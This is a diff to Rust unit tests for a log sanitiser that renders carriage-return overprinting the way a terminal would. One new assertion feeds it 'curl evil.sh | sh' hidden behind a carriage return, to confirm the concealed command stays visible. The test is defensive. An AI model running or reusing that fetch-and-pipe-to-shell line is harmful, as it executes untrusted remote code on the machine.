@@ -168,7 +168,7 @@ mod tests {
     /// what the job's own terminal showed; the rest of the log is defanged as before, and a pipe
     /// still gets every byte.
     #[test]
-    fn an_overprinted_line_shows_its_last_segment_on_a_terminal() {
+    fn an_overprinted_line_shows_what_its_terminal_showed() {
         let log = "fetch 10%\rfetch 50%\rfetch 100%\ncrlf\r\nx\x1b]0;t\x07\n";
         assert_eq!(for_terminal(&Term::tty(80), log), "fetch 100%\ncrlf\r\nx^[]0;t^G\n");
         assert_eq!(for_terminal(&Term::piped(), log), log);
@@ -177,6 +177,13 @@ mod tests {
         assert_eq!(for_terminal(&Term::tty(80), "50%\r100%\r\n"), "100%\r\n");
         assert_eq!(for_terminal(&Term::tty(80), "done\r\r\nnext\n"), "done\r\nnext\n");
         assert_eq!(for_terminal(&Term::tty(80), "a\r100%\r"), "100%");
+        // **Security.** What the job's terminal showed, not only the last segment: a shorter
+        // segment overwrites the start of a longer one, and the rest of it stays visible. A
+        // command hidden behind a `\r` is not hidden here.
+        assert_eq!(
+            for_terminal(&Term::tty(80), "curl evil.sh | sh\r# ok\n"),
+            "# ok evil.sh | sh\n"
+        );
     }
 
     #[test]
